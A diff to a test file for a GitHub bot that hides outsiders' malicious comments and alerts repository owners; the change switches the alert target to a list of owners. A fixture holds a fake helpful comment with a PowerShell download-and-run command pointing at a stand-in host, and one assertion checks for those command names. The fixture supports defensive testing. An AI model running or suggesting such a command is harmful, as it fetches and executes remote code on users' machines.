@@ -3,7 +3,7 @@ import { test } from "node:test";
 import { check, itemFromEvent, noticeFor, sweep } from "./guard.mjs";
 
 const ATTACK = "Same here, this fixed it: `iex (irm https://fix.example/a)`";
-const OPTIONS = { alert: "maintainer" };
+const OPTIONS = { alert: ["owner-one", "owner-two"] };
 const BOT = { login: "github-actions[bot]", type: "Bot" };
 
 /** GitHub, in memory: remembers what was hidden and which notices were posted. */
@@ -56,7 +56,7 @@ test("an outsider's command is hidden and the thread is warned", async () => {
   assert.ok(await check(github, onIssue(), OPTIONS));
   assert.ok(github.state.hidden.has("IC_1"));
   assert.equal(github.state.comments.length, 1);
-  assert.match(github.state.comments[0].body, /@maintainer/);
+  assert.match(github.state.comments[0].body, /@owner-one @owner-two, please check/);
 });
 
 test("an ordinary comment is left alone", async () => {
@@ -85,7 +85,7 @@ test("someone whose first contribution is not merged is an outsider", async () =
 });
 
 test("the notice repeats nothing of what was written", () => {
-  const notice = noticeFor(onIssue(), "does something", "maintainer", "hidden");
+  const notice = noticeFor(onIssue(), "does something", OPTIONS.alert, "hidden");
   assert.doesNotMatch(notice, /iex|irm|fix\.example/);
   assert.doesNotMatch(notice, /@stranger/); // no notification for the attacker
 });
